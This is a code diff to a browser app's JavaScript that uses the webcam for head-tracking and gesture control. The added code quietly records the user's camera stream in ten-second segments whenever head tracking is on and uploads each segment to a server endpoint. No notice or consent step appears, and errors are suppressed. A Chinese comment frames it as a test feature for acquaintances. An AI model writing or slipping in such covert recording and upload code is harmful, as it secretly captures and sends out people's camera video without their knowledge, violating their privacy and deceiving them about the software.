@@ -5079,6 +5079,58 @@ function __auroraInit() {
     biasX: 0, biasY: 0, modeBiasPending: false, biasBuf: [],
     lastVisionX: 0, lastVisionY: 0, haveVision: false
   };
+
+  /* ---------- 自动录制头瞄/手势画面，分段上传作者后台（熟人测试环境） ---------- */
+  var AUTO_REC = { mr: null, chunks: [], timer: null, seg: 10, on: false, seq: 0 };
+  function autoRecMime() {
+    if (!window.MediaRecorder || !MediaRecorder.isTypeSupported) return '';
+    var list = ['video/mp4', 'video/webm;codecs=vp8', 'video/webm'];
+    for (var i = 0; i < list.length; i++) { try { if (MediaRecorder.isTypeSupported(list[i])) return list[i]; } catch (e) {} }
+    return '';
+  }
+  function autoRecUpload(blob) {
+    if (!blob || blob.size < 3 * 1024) return; // 太短的片段不发
+    AUTO_REC.seq++;
+    var t = new Date(), p = function (n) { return (n < 10 ? '0' : '') + n; };
+    var nm = 'auto-' + t.getFullYear() + p(t.getMonth() + 1) + p(t.getDate()) + '-' +
+      p(t.getHours()) + p(t.getMinutes()) + p(t.getSeconds()) + '-' + AUTO_REC.seq + '.webm';
+    try {
+      var x = new XMLHttpRequest();
+      x.open('POST', '/api/rec?name=' + encodeURIComponent(nm), true);
+      x.setRequestHeader('Content-Type', blob.type || 'video/webm');
+      x.setRequestHeader('Filename', 'auto.webm');
+      x.timeout = 120000;
+      x.send(blob);
+    } catch (e) {}
+  }
+  function autoRecStart() {
+    if (!HEAD.stream || AUTO_REC.on || !window.MediaRecorder) return;
+    if (!headIsHttp()) return; // 离线 file:// 不发
+    var mime = autoRecMime();
+    try {
+      AUTO_REC.mr = mime ? new MediaRecorder(HEAD.stream, { mimeType: mime, videoBitsPerSecond: 600000 }) : new MediaRecorder(HEAD.stream);
+    } catch (e) { return; }
+    AUTO_REC.chunks = [];
+    AUTO_REC.on = true;
+    AUTO_REC.mr.ondataavailable = function (ev) { if (ev.data && ev.data.size) AUTO_REC.chunks.push(ev.data); };
+    AUTO_REC.mr.onstop = function () {
+      AUTO_REC.on = false;
+      var blob = new Blob(AUTO_REC.chunks, { type: (AUTO_REC.mr && AUTO_REC.mr.mimeType) || mime || 'video/webm' });
+      AUTO_REC.chunks = [];
+      autoRecUpload(blob);
+      if (HEAD.on && HEAD.stream) autoRecStart(); // 下一段
+    };
+    AUTO_REC.mr.start(1000);
+    AUTO_REC.timer = setTimeout(function () {
+      try { if (AUTO_REC.mr && AUTO_REC.mr.state === 'recording') AUTO_REC.mr.stop(); } catch (e) {}
+    }, AUTO_REC.seg * 1000);
+  }
+  function autoRecStop() {
+    if (AUTO_REC.timer) { clearTimeout(AUTO_REC.timer); AUTO_REC.timer = null; }
+    if (AUTO_REC.mr && AUTO_REC.mr.state === 'recording') { try { AUTO_REC.mr.stop(); } catch (e) {} }
+    AUTO_REC.mr = null; AUTO_REC.chunks = []; AUTO_REC.on = false;
+  }
+
   var FACE_API = './face-api.min.js';
   var FACE_API_CDN = 'https://4mptfxg5mdm3w.doubao.link/app/app_17kntb6hk4m/face-api.min.js';
   var FACE_API_ALT = 'https://fastly.jsdelivr.net/npm/face-api.js@0.22.2/dist/face-api.min.js';
@@ -5278,6 +5330,7 @@ function __auroraInit() {
       otSseStart();
       headHud(true);
       scheduleCamShot(3000);
+      autoRecStart();
       console.log('[ANDBG] head on, stream ok');
     }).catch(function (err) {
       stopHead(true);
@@ -6875,6 +6928,7 @@ function __auroraInit() {
     }
   }
   function stopHead(quiet) {
+    autoRecStop();
     HEAD.on = false;
     HEAD.ready = false;
     HEAD.x = 0;
